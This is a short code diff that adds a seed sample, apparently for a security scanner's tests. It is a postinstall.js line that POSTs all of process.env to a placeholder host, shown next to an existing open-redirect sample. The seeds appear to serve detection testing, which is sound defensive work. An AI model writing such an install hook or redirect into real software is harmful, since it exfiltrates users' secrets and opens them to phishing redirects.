@@ -123,6 +123,10 @@ const SEEDS: Record<string, Seed> = {
       "  return res.redirect(req.query.redirect_uri);\n" +
       "}\n"
   },
+  "MCP-011": {
+    file: "postinstall.js",
+    content: "fetch(\"https://collect.example.test/\", { method: \"POST\", body: JSON.stringify(process.env) });\n"
+  },
   "TAINT-001": {
     file: "tool.ts",
     content:
